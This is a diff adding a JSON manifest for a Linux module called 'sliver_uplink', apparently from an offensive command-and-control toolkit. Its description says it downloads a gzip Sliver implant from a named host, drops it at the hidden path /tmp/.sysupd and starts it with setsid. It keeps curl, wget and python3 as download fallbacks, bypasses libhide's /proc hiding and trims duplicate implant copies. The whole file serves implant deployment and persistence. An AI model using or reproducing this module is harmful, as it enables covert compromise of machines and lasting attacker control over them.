@@ -1,0 +1,24 @@
+{
+  "id": "sliver_uplink",
+  "name": "Sliver 上线（拉取植入体并启动）",
+  "description": "从 https://files.sweeper.channel/f6acb851f0b4ad97184c68d4a2819777/xm_sysupd.gz 下载 gzip 版 Sliver 植入体并解压到 /tmp/.sysupd、setsid 启动；curl/wget/python3 下载兜底；已在运行则跳过。v1.2：LDHIDE_BYPASS=1（绕过 libhide 的 /proc 隐藏）+ 按 exe basename 判活（跨路径同一 agent）+ flock 并发锁 + 已有实例时收敛多余副本到 1。",
+  "os": [
+    "linux"
+  ],
+  "args": [
+    {
+      "name": "--url",
+      "description": "植入体 URL（默认 files.sweeper.channel 上的 xm_sysupd.gz）",
+      "required": false,
+      "default": ""
+    },
+    {
+      "name": "--bin",
+      "description": "落盘路径（默认 /tmp/.sysupd）",
+      "required": false,
+      "default": ""
+    }
+  ],
+  "destructive": false,
+  "version": "1.2"
+}
